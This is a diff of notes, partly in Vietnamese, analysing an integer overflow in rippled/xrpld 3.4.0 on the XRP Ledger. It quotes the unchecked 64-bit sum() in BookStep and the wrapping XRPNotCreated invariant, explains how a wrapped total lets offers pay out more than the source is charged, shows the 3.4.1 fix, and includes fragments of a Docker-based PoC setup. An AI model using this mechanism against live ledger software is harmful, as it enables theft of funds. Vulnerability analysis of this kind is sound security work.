@@ -1,125 +1,3 @@
-XRP Ledger — rippled 3.4.0 — mã lỗi chính + PoC
-Copy nguyên văn từ bài của Veria Labs (https://verialabs.com/blog/biggest-hack-in-crypto-history/)
-Code lấy từ source rippled/xrpld, không sửa một chữ.
-
-Nguồn code chạy được: https://github.com/XRPLF/xrpld/tree/3.4.0
-Bản vá:               https://github.com/XRPLF/xrpld/tree/3.4.1
-
-
-================================================================================
-01. BookStep.cpp — chỗ cộng dồn input của strand (rippled 3.4.0)
-================================================================================
-
-boost::container::flat_multiset<TIn> savedIns;
-// ...
-savedIns.insert(stpAmt.in);
-result = TAmounts<TIn, TOut>(sum(savedIns), sum(savedOuts));
-
-where result.in is the total amount the source account is ultimately charged.
-
-
-================================================================================
-02. BookStep.cpp — hàm sum()
-================================================================================
-
-template <class TCollection>
-static auto
-sum(TCollection const& col)
-{
-    using TResult = std::decay_t<decltype(*col.begin())>;
-    if (col.empty())
-        return TResult{beast::kZero};
-    return std::accumulate(col.begin() + 1, col.end(), *col.begin());
-};
-
-
-================================================================================
-03. XRPAmount — kiểu số bên dưới
-================================================================================
-
-using value_type = std::int64_t;
-
-The addition does not check whether or not the result still fits within the signed 64 bit type.
-
-
-================================================================================
-04. BookStep.cpp — consumeOffer (mỗi offer vẫn trả đủ, chưa wrap)
-================================================================================
-
-auto const dr = offer.send(
-    sb, book_.ingetIssuer(), offer.owner(),
-    toSTAmount(ofrAmt.in, book_.in), j_);
-
-
-================================================================================
-05. InvariantCheck.h — XRPNotCreated accumulator
-================================================================================
-
-class XRPNotCreated
-{
-    std::int64_t drops_ = 0;
-};
-
-
-================================================================================
-06. InvariantCheck.cpp — visitEntry
-================================================================================
-
-case ltACCOUNT_ROOT:
-    drops_ -= (*before)[sfBalance].xrp().drops(); // before
-// ...
-case ltACCOUNT_ROOT:
-    drops_ += (*after)[sfBalance].xrp().drops(); // after
-
-
-================================================================================
-07. InvariantCheck.cpp — finalize
-================================================================================
-
-if (drops_ > 0)
-    return false; // XRP was created
-if (-drops_ != fee.drops())
-    return false; // net change doesn't match the fee
-
-
-================================================================================
-08. Ghép 2 primitive
-================================================================================
-
-result = TAmounts<TIn, TOut>(sum(savedIns), sum(savedOuts)); // BookStep
-// ...
-std::int64_t drops_ = 0; // XRPNotCreated
-
-
-================================================================================
-09. Hitting Both Primitives
-================================================================================
-
-// BookStep: The aggregate wraps to 256, but each offer still pays out in full
-result.in = sum(savedIns); // 2^64 + 256 -> 256
-offer.send(sb, book_.in.getIssuer(), offer.owner(),
-          toSTAmount(ofrAmt.in, book_.in), j_); // maker gets 2^56 + 1
-
-// XRPNotCreated: +2^64+256 (makers) - 256 (source) - fee = 2^64 - fee -> -fee
-if (-drops_ != fee.drops())
-    return false; // never trips: -drops_ wraps to exactly the fee
-
-
-================================================================================
-10. The Fix (rippled 3.4.1)
-================================================================================
-
-return std::accumulate(
-    col.begin() + 1, col.end(), *col.begin(), [](TResult const& a, TResult const & b) {
-        return checkedStepAdd(a, b);
-    });
-
-boost::multiprecision::int128_t drops_ = 0;
-
-
-================================================================================
-11. PoC — full_poc/README.md (nguyên văn)
-================================================================================
 
 BookStep XRP overflow
 
@@ -204,11 +82,7 @@ The Dockerfile implements the public Install xrpld on Ubuntu or Debian steps:
 The documentation installs the latest stable package. This PoC additionally requires the node to report version 3.4.0, so it fails safely if the stable repository advances to another release. On 2026-09-22 the repository supplied xrpld 3.4.0-1.
 
 The documentation's systemctl status xrpld check is not applicable inside a Docker build without systemd. Instead, the build executes xrpld --version, and the replay starts that installed executable directly.
-
-================================================================================
-12. PoC — Dockerfile (nguyên văn)
-================================================================================
-
+Dockerfile
 FROM ubuntu:24.04
 
 ARG DEBIAN_FRONTEND=noninteractive
@@ -234,11 +108,7 @@ WORKDIR /opt/full-poc
 COPY poc.py mainnet-107158146.json ./
 
 ENTRYPOINT ["python3", "/opt/full-poc/poc.py"]
-
-================================================================================
-13. PoC — mainnet-107158146.json (nguyên văn)
-================================================================================
-
+mainnet-107158146.json
 {
   "account_reserve_drops": 1000000,
   "amendment_ids": [
@@ -439,11 +309,7 @@ ENTRYPOINT ["python3", "/opt/full-poc/poc.py"]
   "owner_reserve_drops": 200000,
   "source": "https://s1.ripple.com:51234/"
 }
-
-================================================================================
-14. PoC — poc.py (nguyên văn)
-================================================================================
-
+poc.py
 #!/usr/bin/env python3
 
 from __future__ import annotations
